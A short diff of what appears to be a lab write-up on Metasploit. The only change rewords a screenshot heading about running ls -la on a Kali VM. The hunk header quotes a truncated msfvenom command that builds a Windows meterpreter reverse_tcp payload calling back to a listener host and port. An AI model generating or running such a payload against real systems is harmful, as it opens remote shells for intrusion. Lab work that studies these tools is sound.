@@ -363,6 +363,6 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.34 LPORT=5555 -f e
 <h3> Screenshot showing successful downloads of each archive </h3>
 <img width="1178" height="856" alt="image" src="https://github.com/user-attachments/assets/fd23bfb1-2538-42e6-8409-5de915239942" />
 
-<h3> Screenshot of ls -la on the Kali VM  </h3>
+<h3> Screenshot of the ls -la command on the Kali VM outside of the Metasploit terminal </h3>
 <img width="993" height="647" alt="image" src="https://github.com/user-attachments/assets/484732c7-4f0b-445e-945f-ac967baaf78d" />
 
